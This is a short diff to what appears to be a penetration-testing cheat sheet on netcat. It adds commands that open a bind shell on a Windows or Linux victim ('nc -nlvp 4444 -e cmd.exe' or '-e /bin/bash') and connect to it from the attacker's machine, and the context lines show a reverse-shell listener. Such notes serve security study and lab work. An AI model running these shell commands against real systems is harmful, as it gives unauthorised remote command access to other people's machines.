@@ -26,6 +26,10 @@ root@kali:~# nc -h
 
 ### Create direct shell using nc.exe
 * **-e /bin/bash for Linux victim and -e cmd.exe for Windows victim**
+* Attacker can ping victim
+* Windows victim to listen: nc -nlvp 4444 -e cmd.exe
+* Linux victim to listen: nc -nlvp 4444 -e /bin/bash
+* Attacker to connect to victim: nc -nv victim_ip 4444
 
 ## Create shell listener FIRST
 * For UNSTAGED reversed shell: **nc -nlvp 5678**
